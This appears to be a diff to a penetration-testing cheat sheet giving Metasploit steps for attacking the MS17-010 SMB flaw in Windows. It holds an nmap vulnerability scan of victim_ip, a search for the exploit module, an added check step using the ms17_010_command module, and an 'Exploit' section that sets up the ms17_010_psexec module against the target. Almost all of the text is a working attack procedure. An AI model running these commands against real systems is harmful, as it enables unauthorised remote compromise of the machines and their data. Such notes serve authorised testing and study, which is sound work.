@@ -5,6 +5,12 @@
 * Search vulnerabilites by `nmap -p 139,445 -script=smb-vuln*  victim_ip`
 * msfconsole
 * search ms17-010
+
+Check how success-rate
+* use auxiliary/admin/smb/ms17_010_command
+* set RHOSTS victim_ip
+
+Exploit
 * use windows/smb/ms17_010_psexec
 * show options
 * set RHOST victim_ip
